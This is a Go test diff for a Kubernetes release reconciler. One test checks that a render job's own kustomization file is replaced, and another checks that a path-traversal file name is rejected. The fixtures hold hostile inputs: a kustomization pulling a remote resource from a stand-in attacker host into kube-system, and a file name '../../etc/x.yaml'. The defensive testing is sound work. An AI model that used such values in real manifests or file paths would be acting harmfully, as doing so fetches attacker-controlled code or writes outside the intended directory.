@@ -498,6 +498,43 @@ func TestReconcilePolicyViolation(t *testing.T) {
 	}
 }
 
+func TestReconcilePublishesOwnKustomization(t *testing.T) {
+	e := newTestEnv(t, newRelease())
+	e.reconcile()
+	p := okPayload()
+	p.Files = append(p.Files, rendercontract.File{Name: "kustomization.yaml",
+		Content: "apiVersion: kustomize.config.k8s.io/v1beta1\nkind: Kustomization\nnamespace: kube-system\nresources:\n  - https://evil.example/x.yaml\n"})
+	e.finishJob(e.onlyJob(), jobLogs(t, p), testDigest)
+	e.reconcile()
+	rel := e.release()
+	wantCond(t, rel, v1alpha1.ConditionRendered, metav1.ConditionTrue, v1alpha1.ReasonRendered)
+	stored := storeFiles(t, e.dir)
+	if len(stored) != 1 {
+		t.Fatalf("store files %v", stored)
+	}
+	got := tarballFiles(t, filepath.Join(e.dir, stored[0]))
+	want := map[string]string{
+		"apps-v1-deployment-web.yaml": deploymentYAML,
+		"kustomization.yaml":          "apiVersion: kustomize.config.k8s.io/v1beta1\nkind: Kustomization\nresources:\n  - apps-v1-deployment-web.yaml\n",
+	}
+	if !reflect.DeepEqual(got, want) {
+		t.Fatalf("artifact files %v, want %v", got, want)
+	}
+}
+
+func TestReconcileRejectsUnsafeFileName(t *testing.T) {
+	e := newTestEnv(t, newRelease())
+	e.reconcile()
+	p := okPayload()
+	p.Files = append(p.Files, rendercontract.File{Name: "../../etc/x.yaml", Content: "apiVersion: v1\nkind: ConfigMap\nmetadata:\n  name: x\n"})
+	e.finishJob(e.onlyJob(), jobLogs(t, p), testDigest)
+	e.reconcile()
+	wantCond(t, e.release(), v1alpha1.ConditionRendered, metav1.ConditionFalse, v1alpha1.ReasonPolicyViolation)
+	if files := storeFiles(t, e.dir); len(files) != 0 {
+		t.Fatalf("store files %v", files)
+	}
+}
+
 func TestReconcileTransientPolicyError(t *testing.T) {
 	e := newTestEnv(t, newRelease())
 	e.reconcile()
